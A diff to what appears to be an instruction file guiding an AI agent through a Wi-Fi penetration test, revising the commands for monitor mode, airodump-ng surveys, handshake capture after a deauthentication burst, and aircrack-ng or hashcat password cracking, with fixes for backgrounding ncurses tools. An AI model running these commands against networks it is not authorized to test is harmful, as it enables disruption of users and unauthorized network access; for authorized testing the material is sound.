@@ -18,11 +18,19 @@ mode and packet injection, attached and selected in the Targets/adapter picker.
 2. **Enable monitor mode.**
    - `airmon-ng start <iface>` — e.g. `airmon-ng start wlan1`, producing `wlan1mon`.
 3. **Survey for the target AP.**
-   - `airodump-ng <mon-iface>` runs indefinitely and its live screen can't be read turn-by-turn —
-     bound it and read its written output back instead:
-     `timeout 20 airodump-ng -w survey <mon-iface>` then `cat survey-01.csv` (the CSV is always
-     written alongside the .cap when `-w` is given, regardless of what the live screen shows).
-   - Note the BSSID and channel of the authorized target from that CSV.
+   - `airodump-ng` is an ncurses tool — it opens the terminal directly for its live screen, which
+     doesn't exist when a command tool runs it non-interactively, so it can hang indefinitely even
+     wrapped in `timeout` (confirmed: the exact same command hung with zero output for 50+ seconds
+     outside a real terminal, and only returned once one was attached). Never run it as a plain
+     foreground call — always background it and read the file it writes, even for a short survey:
+     `nohup timeout 20 airodump-ng -w survey <mon-iface> > /dev/null 2>&1 & echo "survey pid $!"`,
+     wait (e.g. `sleep 22`), then `cat survey-01.csv` (the CSV is always written alongside the .cap
+     when `-w` is given, regardless of what the live screen shows) and clean up with
+     `kill <pid> 2>/dev/null`. If 20s shows nothing for the target SSID yet, repeat with a longer
+     window rather than assuming it's out of range.
+   - Note the BSSID and channel of the authorized target from that CSV — this is the first thing
+     worth reporting back to the user (BSSID, channel, encryption, signal strength), not just a
+     silent step on the way to cracking.
 4. **Start capture on the target channel only, in the background.**
    - Each tool call here runs one command and waits for it to exit, so a capture that needs to
      overlap with a deauth burst has to be backgrounded explicitly, not just run first:
@@ -35,8 +43,10 @@ mode and packet injection, attached and selected in the Targets/adapter picker.
 6. **Give it a moment, then stop the capture and check the result.**
    - `sleep 15` (lets a reassociation/handshake land after the deauth), then
      `kill <pid-from-step-4>` to stop airodump-ng cleanly.
-   - `aircrack-ng capture-01.cap` — reports "1 handshake" if successful. If not, repeat steps 4-6
-     with a longer wait before concluding it failed.
+   - `aircrack-ng -b <bssid> capture-01.cap` — reports "1 handshake" if successful. Always pass
+     `-b <bssid>`; without it, a capture with more than one AP in range makes aircrack-ng prompt
+     for a selection, which hangs the same way an un-backgrounded ncurses call does. If no
+     handshake yet, repeat steps 4-6 with a longer wait before concluding it failed.
 7. **Attempt to crack it against a wordlist.**
    - `aircrack-ng -w <wordlist.txt> -b <bssid> capture-01.cap`
    - For GPU-accelerated cracking, convert and use hashcat instead:
